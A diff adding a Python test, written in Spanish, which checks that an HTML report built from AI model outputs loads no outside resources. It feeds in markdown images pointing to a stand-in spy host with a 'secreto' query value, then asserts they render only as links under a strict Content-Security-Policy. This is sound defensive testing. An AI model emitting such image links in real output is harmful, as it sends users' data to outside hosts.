@@ -147,6 +147,24 @@ def test_el_informe_html_tiene_todos_los_apartados_y_escapa_lo_de_los_modelos():
     assert 'id="entrega-b"' in pagina                         # b es la entrega final
 
 
+def test_el_informe_descargado_no_carga_nada_de_fuera():
+    fuera = "https://espia.invalid/x.png?dato=secreto"
+
+    async def prueba():
+        modelo = ModeloGuion(afinar=LISTO, planificar=plan(tarea("a")), revisar=revision(f"![parte]({fuera})"),
+                             trabajar=f"![foto]({fuera})\n\n![otra][ref]\n\n[ref]: {fuera}\n")
+        oficina = Oficina({"guion": modelo}, "guion")
+        oficina.recibir("Encargo inventado.")
+        await oficina.esperar()
+        return generar(oficina.expedientes[0])
+
+    pagina = asyncio.run(prueba())
+    assert "<img" not in pagina
+    assert f'<a href="{fuera}">foto</a>' in pagina             # la dirección se conserva, como enlace
+    cabeza = pagina.split("</head>")[0]
+    assert "Content-Security-Policy" in cabeza and "default-src 'none'" in cabeza and "img-src data:" in cabeza
+
+
 def test_la_api_lista_los_encargos_y_sirve_el_informe():
     modelo = ModeloGuion(afinar=LISTO, planificar=plan(tarea("a")), revisar=revision())
     oficina = Oficina({"guion": modelo}, "guion")
